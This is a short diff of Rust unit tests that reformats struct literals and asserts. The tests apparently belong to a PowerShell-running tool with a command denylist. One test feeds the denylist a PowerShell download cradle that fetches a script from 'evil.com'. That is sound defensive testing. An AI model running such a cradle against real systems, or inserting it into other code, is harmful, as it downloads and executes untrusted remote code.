@@ -219,7 +219,10 @@ mod tests {
 
     #[test]
     fn ps_options_explicit_timeout() {
-        let opts = PsOptions { target: None, timeout_secs: Some(30) };
+        let opts = PsOptions {
+            target: None,
+            timeout_secs: Some(30),
+        };
         assert_eq!(opts.timeout_secs, Some(30));
         assert!(opts.target.is_none());
     }
@@ -227,7 +230,10 @@ mod tests {
     #[test]
     fn ps_options_none_fields_allowed() {
         // PsOptions is only constructed from Rust (not JSON), so both fields can be None.
-        let opts = PsOptions { target: None, timeout_secs: None };
+        let opts = PsOptions {
+            target: None,
+            timeout_secs: None,
+        };
         assert!(opts.target.is_none());
         assert!(opts.timeout_secs.is_none());
     }
@@ -252,7 +258,10 @@ mod tests {
 
     #[test]
     fn ps_options_clone_is_independent() {
-        let opts = PsOptions { target: Some("HOST-A".to_string()), timeout_secs: Some(45) };
+        let opts = PsOptions {
+            target: Some("HOST-A".to_string()),
+            timeout_secs: Some(45),
+        };
         let cloned = opts.clone();
         assert_eq!(cloned.target, opts.target);
         assert_eq!(cloned.timeout_secs, opts.timeout_secs);
@@ -376,7 +385,10 @@ mod tests {
 
     #[test]
     fn denylist_blocks_downloadstring() {
-        assert!(find_denylist_match("(New-Object Net.WebClient).DownloadString('http://evil.com')").is_some());
+        assert!(find_denylist_match(
+            "(New-Object Net.WebClient).DownloadString('http://evil.com')"
+        )
+        .is_some());
     }
 
     #[test]
